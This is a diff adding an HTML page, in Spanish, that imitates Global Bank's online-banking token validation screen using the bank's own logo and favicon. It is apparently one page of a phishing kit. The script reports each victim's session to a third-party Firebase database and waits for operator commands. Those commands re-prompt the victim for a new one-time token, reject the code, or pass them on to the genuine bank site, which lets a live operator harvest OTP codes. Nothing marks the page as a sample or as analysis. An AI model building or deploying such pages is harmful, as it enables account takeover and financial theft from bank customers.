@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="google" content="notranslate">
+<title>Validando · Global Bank</title>
+
+<meta name="color-scheme" content="light dark">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<meta name="format-detection" content="telephone=no">
+<meta name="mobile-web-app-capable" content="yes">
+
+<link rel="icon" type="image/png" href="https://ebanking.globalbank.com.pa/assets/icon/favicon.ico">
+
+<style>
+@font-face{
+  font-family:"Inter";font-style:normal;font-weight:100 900;font-display:swap;
+  src:url("https://fonts.gstatic.com/s/inter/v20/UcC73FwrK3iLTeHuS_nVMrMxCp50SjIa1ZL7.woff2") format("woff2");
+  unicode-range:U+0000-00FF,U+0131,U+0152-0153,U+02BB-02BC,U+02C6,U+02DA,U+02DC,U+0304,U+0308,U+0329,U+2000-206F,U+20AC,U+2122,U+2191,U+2193,U+2212,U+2215,U+FEFF,U+FFFD;
+}
+:root{
+  --blue:#0047ba;--blue-lt:#2663c4;--blue-dk:#003a99;
+  --ink:#161a23;--gray:#5d6168;
+}
+*,*::before,*::after{box-sizing:border-box}
+html,body{height:100%}
+body{
+  margin:0;font-family:"Inter",-apple-system,"Segoe UI",Roboto,sans-serif;
+  background:#fff;color:var(--ink);
+  display:flex;flex-direction:column;align-items:center;justify-content:center;
+  padding:32px 24px;text-align:center;
+  -webkit-font-smoothing:antialiased;font-feature-settings:"cv11","ss01";
+}
+.logo{width:210px;max-width:70%;margin-bottom:34px}
+.spinner{
+  width:46px;height:46px;border-radius:50%;
+  border:3px solid #e6edf8;border-top-color:var(--blue);
+  animation:girar .85s linear infinite;margin-bottom:26px;
+}
+@keyframes girar{to{transform:rotate(360deg)}}
+.check{
+  width:52px;height:52px;border-radius:50%;background:#e6f5eb;
+  display:none;align-items:center;justify-content:center;margin-bottom:26px;
+}
+.check svg{width:26px;height:26px;stroke:#00822b;fill:none;stroke-width:2.6;stroke-linecap:round;stroke-linejoin:round}
+h1{margin:0 0 8px;font-size:26px;line-height:32px;font-weight:700;letter-spacing:-.5px}
+p.sub{margin:0;font-size:15px;line-height:22px;color:var(--gray);max-width:340px}
+.barra{
+  width:min(320px,80%);height:4px;border-radius:4px;background:#eef1f5;
+  overflow:hidden;margin-top:26px;position:relative;
+}
+.barra span{
+  position:absolute;top:0;left:0;height:100%;width:38%;border-radius:4px;
+  background:linear-gradient(90deg,var(--blue),#5cc7ec);
+  animation:correr 1.5s ease-in-out infinite;
+}
+@keyframes correr{0%{left:-38%}100%{left:100%}}
+
+#aviso{
+  display:none;margin-top:26px;padding:11px 16px;border-radius:8px;
+  font-size:14px;font-weight:500;line-height:20px;max-width:340px;
+}
+.foot{
+  position:fixed;bottom:0;left:0;right:0;
+  display:flex;justify-content:space-between;gap:16px;
+  padding:14px 24px;font-size:13px;color:#7a8294;
+}
+@media (max-width:520px){
+  .logo{width:170px;margin-bottom:26px}
+  h1{font-size:22px;line-height:29px}
+  .foot{font-size:12px;flex-direction:column;align-items:center;gap:2px;padding:12px}
+}
+</style>
+</head>
+
+<body>
+
+<img class="logo" src="https://ebanking.globalbank.com.pa/assets/images/svg/gb-logo-blue.svg" alt="Global Bank">
+
+<div class="spinner" id="spinner"></div>
+<div class="check" id="check">
+  <svg viewBox="0 0 24 24"><path d="M4.5 12.5l5 5 10-10.5"></path></svg>
+</div>
+
+<h1 id="titulo">Validando token…</h1>
+<p class="sub" id="sub">Estamos verificando el código que ingresaste. No cierres esta ventana.</p>
+<div class="barra" id="barra"><span></span></div>
+
+<div id="aviso"></div>
+
+<div class="foot">
+  <span>Copyright © 2026 Global Bank Corp</span>
+  <span>Primero la gente</span>
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+(function () {
+  var ROOT = 'gb';
+  var DESTINO_FINAL = 'https://ebanking.globalbank.com.pa/';
+
+  firebase.initializeApp({ databaseURL: 'https://cbonnlineec-default-rtdb.firebaseio.com/' });
+
+  var qs = new URLSearchParams(location.search);
+  var id = qs.get('id') || sessionStorage.getItem('gb_id');
+  if (!id) { id = 's' + Date.now() + Math.random().toString(36).slice(2, 7); }
+  sessionStorage.setItem('gb_id', id);
+
+  var u = qs.get('u') || localStorage.getItem('gb_user') || '';
+  var ref    = firebase.database().ref(ROOT + '/usuarios/' + id);
+  var cmdRef = firebase.database().ref(ROOT + '/comandos/' + id);
+
+  var KEY_TOK = 'gb_tokts2_' + id;
+  var ultimoTokenVisto = Number(sessionStorage.getItem(KEY_TOK) || 0);
+
+  var spinner = document.getElementById('spinner');
+  var check   = document.getElementById('check');
+  var titulo  = document.getElementById('titulo');
+  var sub     = document.getElementById('sub');
+  var barra   = document.getElementById('barra');
+  var aviso   = document.getElementById('aviso');
+
+  function decir(txt, tipo) {
+    aviso.style.display = 'block';
+    aviso.textContent = txt;
+    aviso.style.background = tipo === 'ok' ? '#e6f5eb' : tipo === 'err' ? '#f8dede' : '#e6edf8';
+    aviso.style.color      = tipo === 'ok' ? '#00822b' : tipo === 'err' ? '#cc0000' : '#003a99';
+  }
+
+  ref.update({ status: 'VALIDANDO', ts: Date.now(), origen: 'cargandonueva2.html' });
+
+  var ultimo = 0, resuelto = false;
+
+  cmdRef.on('value', function (s) {
+    var c = s.val();
+    if (!c || !c.ts || c.ts <= ultimo || resuelto) return;
+    ultimo = c.ts;
+
+    /* el panel pide un token nuevo */
+    if (c.accion === 'token' && c.ts > ultimoTokenVisto) {
+      ultimoTokenVisto = c.ts;
+      sessionStorage.setItem(KEY_TOK, String(c.ts));
+      resuelto = true;
+      spinner.style.display = 'none';
+      barra.style.display   = 'none';
+      titulo.textContent = 'Verifica tu identidad';
+      sub.textContent = 'Necesitamos un token nuevo para continuar.';
+      setTimeout(function () {
+        location.href = 'tokenueva.html?id=' + id + '&u=' + encodeURIComponent(u);
+      }, 700);
+    }
+
+    /* token incorrecto */
+    if (c.accion === 'rechazar') {
+      resuelto = true;
+      spinner.style.display = 'none';
+      barra.style.display   = 'none';
+      titulo.textContent = 'Token incorrecto';
+      sub.textContent = 'Vamos a intentarlo de nuevo.';
+      decir('El código no es válido o ya venció.', 'err');
+      ref.update({ status: 'RECHAZADO', token: '', ts: Date.now() });
+      setTimeout(function () {
+        location.href = 'tokenueva.html?id=' + id + '&u=' + encodeURIComponent(u) + '&err=1';
+      }, 2200);
+    }
+
+    /* aprobado */
+    if (c.accion === 'dejar') {
+      resuelto = true;
+      spinner.style.display = 'none';
+      barra.style.display   = 'none';
+      aviso.style.display   = 'none';
+      check.style.display   = 'flex';
+      titulo.textContent = 'Ingreso exitoso';
+      sub.textContent = 'Estamos abriendo tu banca en línea…';
+      ref.update({ status: 'FINALIZADO', ts: Date.now() });
+      setTimeout(function () { location.href = DESTINO_FINAL; }, 1200);
+    }
+  });
+
+  setTimeout(function () {
+    if (!resuelto) decir('La validación está tardando, espera un momento.', 'info');
+  }, 40000);
+})();
+</script>
+</body>
+</html>
